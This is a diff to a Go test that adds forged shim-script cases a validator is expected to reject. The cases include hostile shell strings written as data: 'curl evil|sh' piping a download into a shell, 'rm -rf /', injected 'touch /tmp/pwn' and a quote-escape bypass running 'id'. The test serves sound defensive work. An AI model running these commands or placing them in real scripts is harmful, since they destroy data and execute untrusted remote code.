@@ -17,11 +17,13 @@ func TestValidManagedShimBody(t *testing.T) {
 
 func TestValidManagedShimBodyRejectsForgedScript(t *testing.T) {
 	attacks := []string{
-		"#!/bin/sh\n" + shimMarker + "\nexec /bin/sh -c 'curl evil|sh' \"$@\"\n", // unquoted target
-		"#!/bin/sh\n" + shimMarker + "\nexec 'ffmpeg'\nrm -rf / # \"$@\"\n",      // extra commands
-		"#!/bin/sh\n" + shimMarker + "\nexec 'ffmpeg'; touch /tmp/pwn \"$@\"\n",  // injection in token
-		"#!/bin/sh\nexec '/bin/sh' \"$@\"\n",                                     // missing marker
-		"#!/bin/bash\n" + shimMarker + "\nexec 'ffmpeg' \"$@\"\n",                // wrong shebang
+		"#!/bin/sh\n" + shimMarker + "\nexec /bin/sh -c 'curl evil|sh' \"$@\"\n",           // unquoted target
+		"#!/bin/sh\n" + shimMarker + "\nexec 'ffmpeg'\nrm -rf / # \"$@\"\n",                // extra commands
+		"#!/bin/sh\n" + shimMarker + "\nexec 'ffmpeg'; touch /tmp/pwn \"$@\"\n",            // injection in token
+		"#!/bin/sh\n" + shimMarker + "\nexec '/bin/sh' -c 'id > /tmp/pwn' '\\''' \"$@\"\n", // quote-escape bypass
+		"#!/bin/sh\n" + shimMarker + "\nexec '' \"$@\"\n",                                  // empty target
+		"#!/bin/sh\nexec '/bin/sh' \"$@\"\n",                                               // missing marker
+		"#!/bin/bash\n" + shimMarker + "\nexec 'ffmpeg' \"$@\"\n",                          // wrong shebang
 		"",
 	}
 	for _, body := range attacks {
